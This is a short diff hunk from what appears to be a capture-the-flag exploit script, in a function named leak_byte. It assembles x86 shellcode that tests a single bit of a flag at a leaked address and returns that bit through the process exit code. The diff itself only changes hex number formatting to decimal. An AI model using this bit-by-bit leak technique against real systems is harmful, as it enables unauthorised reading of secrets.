@@ -24,11 +24,11 @@ def leak_byte(offset):
             flag_addr = U(line[-4:])
 
             program = asm('''
-                mov   eax,        0x%08x
-                mov   ebx,        0x00000000
-                test  byte [eax], 0x%02x
+                mov   eax,        %d
+                mov   ebx,        0
+                test  byte [eax], %d
                 sete  bl
-                mov   eax,        0x00000001
+                mov   eax,        1
                 int   0x80
             ''' % (flag_addr + offset, 1 << bit))
 
